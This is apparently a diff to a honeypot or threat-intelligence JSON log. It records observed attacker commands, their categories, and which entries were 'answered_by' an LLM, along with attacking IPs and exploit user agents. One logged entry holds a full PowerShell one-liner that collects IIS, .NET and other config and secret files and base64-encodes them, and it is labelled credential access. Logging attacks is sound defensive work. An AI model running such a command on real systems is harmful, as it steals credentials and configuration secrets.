@@ -42799,6 +42799,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell (Get-CimInstance Win32_ComputerSystem).Domain",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "powershell -nop -c \"$o=@();foreach($f in @('C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config','C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config','C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config')){if(Test-Path $f){$o+=('#FILE'+$f);$o+=[IO.File]::ReadAllText($f)}};$dr=(gdr -PSProvider FileSystem).Name|sort -Unique;foreach($d in $dr){if($d -ne 'C'){if(Test-Path ($d+':\\')){gci ($d+':\\') -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First 60|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}}};foreach($r in @('C:\\inetpub','C:\\wwwroot','C:\\sites','C:\\Users','C:\\ProgramData')){if(Test-Path $r){gci $r -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First 50|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}};[Console]::Out.Write([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($o-join[char]10)))\"",
       "category": "credential access",
       "times_seen": 2,
@@ -42943,6 +42952,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\w1b482.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\w1bf82.cmd",
       "category": "other",
       "times_seen": 1,
@@ -43024,7 +43042,34 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\w4cd9c.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\w4e8da.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\w53d29.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\w53e6f.cmd",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -43088,6 +43133,15 @@
     },
     {
       "command": "%TEMP%\\w7cf39.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\w85074.cmd",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -43259,6 +43313,15 @@
     },
     {
       "command": "%TEMP%\\wcca16.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\wcd4a5.cmd",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -46804,7 +46867,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-21",
-      "requests": 1128,
+      "requests": 1170,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -47068,7 +47131,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-21",
-      "requests": 12475,
+      "requests": 14151,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -48611,6 +48674,17 @@
       "source": "observed"
     },
     {
+      "ip": "195.201.168.74",
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "requests": 30,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "198.34.98.179",
       "first_seen": "2026-12-20",
       "last_seen": "2026-12-21",
@@ -49114,7 +49188,7 @@
       "ip": "45.156.87.133",
       "first_seen": "2026-12-18",
       "last_seen": "2026-12-21",
-      "requests": 58,
+      "requests": 113,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-exploit/1.0"
